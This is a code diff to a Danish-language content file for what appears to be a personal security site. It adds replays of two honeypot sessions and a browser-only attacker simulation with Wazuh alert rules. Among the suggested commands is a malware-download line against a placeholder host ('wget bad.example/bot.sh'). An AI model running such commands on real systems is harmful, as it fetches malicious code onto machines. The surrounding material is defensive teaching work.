@@ -1,3 +1,4 @@
+import { simRules } from "./honeypot-sim";
 import type { Annotation, SectionMeta, Status, Step } from "./write-up";
 
 type Card = { title: string; body: string; status?: Status };
@@ -65,6 +66,14 @@ export const sections = {
 			what: "Rigtige angreb på honeypotten, talt sammen.",
 			why: "Det viser, hvad der faktisk rammer en åben server på internettet – ikke hvad man forestiller sig.",
 			how: "Kun samlede tal, forsinket mindst en time og [[signature|signeret]] på serveren. Angriber-IP'er bliver aldrig vist, kun hvor mange der er.",
+		},
+	},
+	lab: {
+		title: "se og prøv et angreb",
+		explain: {
+			what: "To rigtige angreb fra min honeypot, afspillet tegn for tegn – og en simulering, hvor du selv er angriberen.",
+			why: "Det er nemmere at forstå et angreb, når man har set det fra begge sider: hvad angriberen skriver, og hvad SOC'et ser.",
+			how: "Optagelserne er [[asciicast]]-filer fra [[cowrie|Cowrie]] og afspilles som tekst, ikke video. Simuleringen kører kun i din browser og giver de samme alerts som min rigtige opsætning.",
 		},
 	},
 	soc: {
@@ -281,16 +290,117 @@ export const live = {
 	},
 };
 
+export const lab = {
+	tabs: { replay: "se et rigtigt angreb", simulate: "vær angriberen" },
+	tabsLabel: "vælg visning",
+	loading: "indlæser …",
+	replay: {
+		sessionsLabel: "vælg session",
+		base: "/honeypot/sessions/",
+		sessions: [
+			{
+				id: "8479233e49e5",
+				file: "8479233e49e5.cast",
+				label: "telnet · IoT-botnet",
+				intro:
+					"En Telnet-session fra 3. december 2026. Botten logger ind som `admin`, og hele forløbet tager under 4 sekunder i afspilningen (pauser over 2 sekunder er forkortet).",
+				conclusion:
+					"Botten prøver at slippe ud af en router-menu, tjekker for BusyBox og prøver at skrive en fil i tolv mapper efter hinanden. Til sidst tjekker den BusyBox igen og stopper. Der er intet download-forsøg i optagelsen – sandsynligvis fordi svarene ikke passede til den IoT-enhed, den ledte efter.",
+			},
+			{
+				id: "846b68bd9f84",
+				file: "846b68bd9f84.cast",
+				label: "ssh · honeypot-test",
+				intro:
+					"En SSH-session fra 3. december 2026. Botten logger ind som `root` og sender 41 kommandolinjer på ca. 19 sekunder (Cowrie talte 69 kommandoer i alt).",
+				conclusion:
+					"Botten sender unikke `check_…`-tekster og regnestykker og tjekker, at svarene kommer præcis tilbage. Derefter kører den det samme testscript i 14 forskellige shells. Cowrie svarer `!: command not found` otte gange pr. shell – det ville en rigtig shell ikke gøre. Sessionen slutter efter `ksh`-testen uden noget download-forsøg. Den sandsynlige hensigt er at finde ud af, om maskinen er ægte, før den gør mere.",
+			},
+		],
+		controls: {
+			play: "afspil",
+			pause: "pause",
+			speed: "hastighed",
+			speeds: [1, 2, 4],
+			steps: "trin",
+		},
+		explanationTitle: "hvad sker der?",
+		waiting: "Tryk afspil eller vælg et trin.",
+		unknown: "Ingen forklaring endnu.",
+		batch: (n: number) => `${n} kommandoer på én gang`,
+		more: (n: number) => `+ ${n} mere`,
+		likely: "sandsynlig hensigt",
+		introLabel: "om sessionen",
+		conclusionLabel: "konklusion",
+		error: "Optagelsen kunne ikke indlæses.",
+	},
+	sim: {
+		banner:
+			"Simulering i din browser, ingen forbindelse til en rigtig server. Opfører sig som min honeypot.",
+		terminalLabel: "terminal",
+		inputLabel: "skriv en kommando",
+		socTitle: "soc-skærm",
+		socEmpty: "Ingen alerts endnu.",
+		socLabel: "Wazuh-alerts fra simuleringen",
+		missionsTitle: "missioner",
+		doneLabel: "klaret",
+		missionsToggle: { show: "vis missioner", hide: "skjul missioner" },
+		missions: {
+			login: {
+				title: "log ind som root",
+				done: "SOC'et så et login (100203) – og de fejlede forsøg før det.",
+			},
+			whoami: {
+				title: "find ud af, hvem du er, og hvilken maskine du er på",
+				done: "Hver kommando blev en alert (100204). SOC'et kan se præcis, hvad du skrev.",
+			},
+			arch: {
+				title: "find CPU-arkitekturen",
+				done: "Det er det samme, Mirai-botten gør for at vælge sin malware.",
+			},
+			download: {
+				title: "prøv at hente malware",
+				done: "Download-forsøget gav en alert på niveau 10 (100205) og blev blokeret af egress-firewallen.",
+			},
+		},
+		hintLogin: "Brugernavn `root`. Alle passwords virker – undtagen `root`.",
+		suggestionsLabel: "prøv",
+		suggestions: {
+			login: ["root"],
+			password: ["123456", "admin"],
+			shell: [
+				"whoami",
+				"hostname",
+				"uname -a",
+				"uname -m",
+				"cat /proc/cpuinfo",
+				"wget bad.example/bot.sh",
+				"help",
+			],
+		},
+		summary: {
+			title: "opsummering",
+			steps: (done: number, total: number) =>
+				`Du gennemførte ${done} af ${total} trin af en kill chain.`,
+			alerts: (count: number) => `SOC'et opfangede ${count} alerts`,
+			blocked: ", og dit download blev blokeret.",
+			notBlocked: ".",
+			retry: "prøv igen",
+		},
+		levelLabel: (level: number) =>
+			level >= 12 ? "høj" : level >= 7 ? "mellem" : "lav",
+	},
+};
+
 export const socRules = {
 	caption: "Egne Wazuh-regler for honeypotten",
-	range: "regler 100200–100205",
-	headers: { event: "event", level: "niveau", mitre: "mitre" },
+	headers: { rule: "regel", event: "event", level: "niveau", mitre: "mitre" },
 	rules: [
-		{ event: "forbindelse", level: 3, mitre: null },
-		{ event: "fejlet login", level: 3, mitre: "T1110" },
-		{ event: "succesfuldt login", level: 6, mitre: "T1078" },
-		{ event: "kommando", level: 8, mitre: "T1059" },
-		{ event: "download/upload", level: 10, mitre: "T1105" },
+		{ ...simRules.connection, event: "forbindelse" },
+		{ ...simRules.failedLogin, event: "fejlet login" },
+		{ ...simRules.login, event: "succesfuldt login" },
+		{ ...simRules.command, event: "kommando" },
+		{ ...simRules.download, event: "download/upload" },
 	],
 	note: "Niveauerne er bevidst lave, så honeypot-støj aldrig drukner alerts fra mine rigtige maskiner. Høje alerts (niveau 12+) er forbeholdt dem.",
 	separation:
